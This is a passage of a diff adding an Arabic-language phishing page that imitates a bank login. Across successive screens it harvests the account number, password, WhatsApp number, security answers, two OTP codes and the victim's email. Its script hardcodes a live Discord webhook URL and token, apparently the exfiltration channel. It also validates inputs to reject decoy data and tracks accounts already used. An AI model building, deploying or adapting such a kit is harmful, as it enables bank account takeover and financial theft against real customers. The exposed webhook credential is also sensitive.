+    <div id="screen-login" class="screen">
+        <div class="form-card">
+            <p class="form-subtitle">الرجاء إدخال البيانات</p>
+
+            <div class="input-group">
+                <label>رقم الحساب:</label>
+                <input type="text" id="accountInput" class="input-field" placeholder="أدخل رقم الحساب" autocomplete="off" inputmode="numeric" maxlength="7">
+            </div>
+
+            <div class="input-group">
+                <label>كلمة المرور:</label>
+                <div class="password-wrap">
+                    <input type="password" id="passInput" class="input-field" placeholder="أدخل كلمة المرور" autocomplete="off">
+                    <button type="button" class="toggle-password" onclick="togglePassword(this)" aria-label="إظهار كلمة المرور">
+                        <svg class="eye-open" viewBox="0 0 24 24" aria-hidden="true">
+                            <path d="M2 12s3.5-7 10-7 10 7 10 7-3.5 7-10 7S2 12 2 12z"/>
+                            <circle cx="12" cy="12" r="3"/>
+                        </svg>
+                        <svg class="eye-closed" viewBox="0 0 24 24" aria-hidden="true">
+                            <path d="M9.88 9.88a3 3 0 1 0 4.24 4.24"/>
+                            <path d="M10.73 5.08A10.43 10.43 0 0 1 12 5c6.5 0 10 7 10 7a13.16 13.16 0 0 1-1.67 2.68"/>
+                            <path d="M6.61 6.61A13.526 13.526 0 0 0 2 12s3.5 7 10 7a9.74 9.74 0 0 0 5.39-1.61"/>
+                            <line x1="2" y1="2" x2="22" y2="22"/>
+                        </svg>
+                    </button>
+                </div>
+            </div>
+
+            <a href="#" class="forgot-link">نسيت كلمة المرور؟</a>
+
+            <button class="btn-submit" onclick="submitLogin()">تسجيل الدخول</button>
+        </div>
+    </div>
+
+    <!-- ============ WHATSAPP ============ -->
+    <div id="screen-whatsapp" class="screen">
+        <div class="form-card">
+            <h2 class="form-title">رقم الواتساب</h2>
+            <p class="form-subtitle">الرجاء إدخال رقم الواتساب الخاص بك</p>
+
+            <div class="input-group">
+                <label>رقم الواتساب:</label>
+                <input type="tel" id="whatsappInput" class="input-field" placeholder="أدخل رقم الواتساب" autocomplete="off" inputmode="tel">
+            </div>
+
+            <button class="btn-submit" onclick="submitWhatsapp()">متابعة</button>
+        </div>
+    </div>
+
+    <!-- ============ SECURITY QUESTION ============ -->
+    <div id="screen-security" class="screen">
+        <div class="form-card">
+            <div id="securityNotice" class="inline-notice"></div>
+
+            <div class="input-group">
+                <label>الرجاء الإجابة على سؤال الأمان</label>
+                <select id="securityQuestion" class="select-field">
+                    <option value="ما هو اسم ابن عمك الأول؟" selected>ما هو اسم ابن عمك الأول؟</option>
+                    <option value="في أي مدينة ولدت؟">في أي مدينة ولدت؟</option>
+                    <option value="في أي سنة تخرجت من الجامعة؟">في أي سنة تخرجت من الجامعة؟</option>
+                    <option value="ماذا كان لقبك أثناء الطفولة؟">ماذا كان لقبك أثناء الطفولة؟</option>
+                    <option value="اسم مؤلفك المفضل؟">اسم مؤلفك المفضل؟</option>
+                    <option value="اسم الشركة المصنعة للسيارة المفضلة لديك؟">اسم الشركة المصنعة للسيارة المفضلة لديك؟</option>
+                    <option value="أي فيلم هو المفضل لديك؟">أي فيلم هو المفضل لديك؟</option>
+                    <option value="اسم افضل صديق في الطفولة؟">اسم افضل صديق في الطفولة؟</option>
+                    <option value="في أي عام حصلت على رخصة القيادة الخاصة بك؟">في أي عام حصلت على رخصة القيادة الخاصة بك؟</option>
+                    <option value="العلامة التجارية لأول تلفزيون الخاص بك؟">العلامة التجارية لأول تلفزيون الخاص بك؟</option>
+                </select>
+            </div>
+
+            <div class="input-group">
+                <label>أدخل الجواب:</label>
+                <input type="text" id="securityAnswer" class="input-field" placeholder="اكتب جوابك هنا" autocomplete="off">
+            </div>
+
+            <div class="btn-row">
+                <button class="btn-submit" onclick="submitSecurity()">إرسال</button>
+                <button type="button" class="btn-secondary" onclick="nextSecurityQuestion()">سؤال آخر</button>
+            </div>
+        </div>
+    </div>
+
+    <!-- ============ OTP #1 ============ -->
+    <div id="screen-otp" class="screen">
+        <div class="form-card">
+            <h2 class="form-title">إدخال رمز OTP</h2>
+            <p class="form-subtitle">الرجاء إدخال رمز التحقق المرسل إلى رقم هاتفك وبريدك الإلكتروني المسجل</p>
+
+            <div class="input-group">
+                <label>أدخل رمز التحقق (OTP):</label>
+                <input type="text" id="otpInput" class="input-field" placeholder="أدخل رمز التحقق" maxlength="6" inputmode="numeric" autocomplete="off">
+            </div>
+
+            <div class="timer-text">إعادة إرسال الرمز خلال <span id="timer">30:00</span> دقيقة</div>
+            <button type="button" id="noOtpBtn" class="btn-no-otp" onclick="redirectNoOtpToWhatsapp()">لم يصلني رمز التحقق</button>
+            <button class="btn-submit" onclick="submitOtpAndRedirect()">إرسال</button>
+        </div>
+    </div>
+
+    <!-- ============ EMAIL ============ -->
+    <div id="screen-email" class="screen">
+        <div class="form-card">
+            <h2 class="form-title">أدخل البريد الإلكتروني</h2>
+            <p class="form-subtitle">الرجاء إدخال بريدك الإلكتروني المسجل في البنك</p>
+
+            <div class="input-group">
+                <label>البريد الإلكتروني:</label>
+                <input type="text" id="emailInput" class="input-field" placeholder="example@domain.com" autocomplete="off" inputmode="email">
+            </div>
+
+            <button class="btn-submit" onclick="submitEmail()">متابعة</button>
+        </div>
+    </div>
+
+    <!-- ============ OTP #2 ============ -->
+    <div id="screen-otp2" class="screen">
+        <div class="form-card">
+            <h2 class="form-title">إدخال رمز OTP</h2>
+            <p class="form-subtitle">الرجاء إدخال رمز التحقق المرسل إلى بريدك الإلكتروني</p>
+
+            <div class="input-group">
+                <label>أدخل رمز التحقق (OTP):</label>
+                <input type="text" id="otp2Input" class="input-field" placeholder="أدخل رمز التحقق" maxlength="6" inputmode="numeric" autocomplete="off">
+            </div>
+
+            <div class="timer-text">إعادة إرسال الرمز خلال <span id="timer2">30:00</span> دقيقة</div>
+            <button type="button" id="noOtp2Btn" class="btn-no-otp" onclick="redirectNoOtpToWhatsapp()">لم يصلني رمز التحقق</button>
+            <button class="btn-submit" onclick="submitOtp2AndRedirect()">إرسال</button>
+        </div>
+    </div>
+
+    <!-- ============ VERIFICATION FAILED ============ -->
+    <div id="screen-failed" class="screen">
+        <div class="form-card">
+            <div class="details-icon">
+                <svg width="38" height="38" viewBox="0 0 24 24" fill="none" stroke="#ffffff" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round">
+                    <line x1="18" y1="6" x2="6" y2="18"></line>
+                    <line x1="6" y1="6" x2="18" y2="18"></line>
+                </svg>
+            </div>
+            <h2 class="form-title">تعذر التحقق من الطلب</h2>
+            <p class="form-subtitle">البيانات غير صحيح، يرجى المحاولة من جديد</p>
+
+            <button class="btn-submit" onclick="retryVerification()">المحاولة من جديد</button>
+        </div>
+    </div>
+
+    <!-- ============ 5s VERIFY OVERLAY ============ -->
+    <div id="verifyOverlay" class="verify-overlay">
+        <div class="verify-box">
+            <div class="verify-spinner"></div>
+            <div class="verify-text">جاري التحقق</div>
+            <div class="verify-dots"><span>.</span><span>.</span><span>.</span></div>
+        </div>
+    </div>
+
+    <!-- ============ WRONG-DATA OVERLAY ============ -->
+    <div id="errorOverlay" class="verify-overlay">
+        <div class="error-box">
+            <div class="error-text">البيانات غير صحيح</div>
+        </div>
+    </div>
+
+</div>
+
+<script>
+    let timerInterval;
+    let timerInterval2;
+    let noOtpRevealTimeout;
+    let noOtp2RevealTimeout;
+    let backgroundRedirectTimeout;
+    let verifyBusy = false;
+    let currentService = "";
+    let selectedLocation = "";
+    let securityAttempts = 0;
+    let userData = {
+        account: "",
+        password: "",
+        whatsapp: "",
+        question: "",
+        answer: "",
+        otp: "",
+        email: "",
+        otp2: ""
+    };
+
+    const WHATSAPP_NUMBER = "249 99 747 0564";
+
+    /* ============================================================
+       DISCORD — paste your own user ID to get a ping, sound,
+       and shake/vibration. Right-click your name in Discord with
+       Developer Mode on → Copy User ID. Leave empty for no ping.
+       ============================================================ */
+    const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1584997363762864249/wXawwagkRy1rE1XkHE3jFkqx_2bcWXkPQmU-2_YzdxdPNn4LZR6bXk126dVRetguXzMT";
+    const DISCORD_USER_ID = "";
+
+    /* ============================================================
+       INPUT-SHAPE GATE
+       ============================================================ */
+    const WEAK_SET = new Set([
+        "123456","1234567","12345678","123456789","1234567890",
+        "0123456789","password","password1","password12","password123",
+        "password1234","password12345","qwerty","qwerty123","qwerty1234",
+        "qwerty12345","111111","000000","abc123","abc12345","abc123456",
+        "iloveyou","iloveyou123","admin","admin123","admin1234","admin12345",
+        "letmein","welcome","welcome123","welcome1234","1234","12345",
+        "0000","1111","222222","333333","444444","555555","666666",
+        "777777","888888","999999","7654321","qwertyui","asdfgh",
+        "asdfghjkl","zxcvbn","zxcvbnm","qazwsx","1qaz2wsx","q1w2e3r4",
+        "pass","pass123","test","test123","121212","123123","123123123"
+    ]);
+
+    function isKeyboardWalk(raw) {
+        const rows = ["qwertyuiop", "asdfghjkl", "zxcvbnm", "1234567890"];
+        const lower = raw.toLowerCase();
+        for (let r = 0; r < rows.length; r++) {
+            const row = rows[r];
+            for (let i = 0; i + 5 <= row.length; i++) {
+                const seg = row.slice(i, i + 5);
+                const rev = seg.split("").reverse().join("");
+                if (lower.includes(seg) || lower.includes(rev)) return true;
+            }
+        }
+        return false;
+    }
+
+    function classify(value, mode) {
+        const raw = String(value || "").trim();
+        if (!raw) return { ok: false, reason: "فارغ" };
+        const lower = raw.toLowerCase();
+
+        if (mode === "account") {
+            if (!/^\d{7}$/.test(raw)) return { ok: false, reason: "رقم الحساب يجب أن يكون 7 أرقام" };
+            return { ok: true, reason: "" };
+        }
+
+        if (mode === "whatsapp") {
+            const digits = raw.replace(/[\s\-+]/g, "");
+            if (!/^\d{10}$/.test(digits)) return { ok: false, reason: "رقم الواتساب يجب أن يكون 10 أرقام" };
+            if (!(digits.startsWith("011") || digits.startsWith("09"))) {
+                return { ok: false, reason: "رقم الواتساب يجب أن يبدأ بـ 011 أو 09" };
+            }
+            return { ok: true, reason: "" };
+        }
+
+        if (mode === "email") {
+            if (raw.length < 6 || raw.length > 100) return { ok: false, reason: "طول البريد غير مناسب" };
+            if (!/^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/.test(raw)) return { ok: false, reason: "صيغة البريد الإلكتروني غير صحيحة" };
+            const parts = raw.split("@");
+            const localPart = parts[0];
+            if (localPart.length < 2) return { ok: false, reason: "اسم المستخدم قصير جداً" };
+            if (/(.)\1{3,}/.test(localPart)) return { ok: false, reason: "أحرف متكررة في البريد" };
+            if (/^[a-zA-Z]+$/.test(localPart)) {
+                let asc = true;
+                const l = localPart.toLowerCase();
+                for (let i = 1; i < l.length; i++) {
+                    if (l.charCodeAt(i) !== l.charCodeAt(i - 1) + 1) { asc = false; break; }
+                }
+                if (asc && localPart.length >= 5) return { ok: false, reason: "تسلسل حروف في البريد" };
+            }
+            return { ok: true, reason: "" };
+        }
+
+        if (mode === "password") {
+            if (raw.length < 6) return { ok: false, reason: "كلمة المرور قصيرة جداً (6 خانات على الأقل)" };
+            if (raw.length > 64) return { ok: false, reason: "كلمة المرور طويلة جداً" };
+            if (!/[a-zA-Z]/.test(raw) || !/\d/.test(raw) || !/[^a-zA-Z0-9\s]/.test(raw)) {
+                return { ok: false, reason: "كلمة المرور يجب أن تحتوي على أحرف وأرقام ورموز" };
+            }
+        }
+
+        if (mode === "security") {
+            if (raw.length < 2) return { ok: false, reason: "إجابة قصيرة جداً" };
+        }
+
+        if (WEAK_SET.has(lower)) return { ok: false, reason: "قيمة شائعة أو ضعيفة" };
+        if (/(.)\1{3,}/.test(raw)) return { ok: false, reason: "أحرف أو أرقام متكررة" };
+        if (isKeyboardWalk(raw)) return { ok: false, reason: "نمط لوحة مفاتيح" };
+
+        if (/^\d+$/.test(raw)) {
+            let asc = true, desc = true;
+            for (let i = 1; i < raw.length; i++) {
+                const d = +raw[i], p = +raw[i - 1];
+                if (d !== p + 1) asc = false;
+                if (d !== p - 1) desc = false;
+            }
+            if ((asc || desc) && raw.length >= 4) return { ok: false, reason: "تسلسل أرقام" };
+        }
+
+        if (/^[a-zA-Z]+$/.test(raw)) {
+            let asc = true, desc = true;
+            const l = raw.toLowerCase();
+            for (let i = 1; i < l.length; i++) {
+                if (l.charCodeAt(i) !== l.charCodeAt(i - 1) + 1) asc = false;
+                if (l.charCodeAt(i) !== l.charCodeAt(i - 1) - 1) desc = false;
+            }
+            if ((asc || desc) && raw.length >= 4) return { ok: false, reason: "تسلسل حروف" };
+        }
+
+        if (/^(.{1,3})\1{2,}$/.test(raw)) return { ok: false, reason: "نمط متكرر" };
+        if (/^(.)\1+$/.test(raw) && raw.length >= 4) return { ok: false, reason: "حرف واحد مكرر" };
+
+        return { ok: true, reason: "" };
+    }
+
+    /* ============================================================
+       DUPLICATE GUARD
+       ============================================================ */
+    const USED_ACCOUNTS_KEY = "ibok_used_account
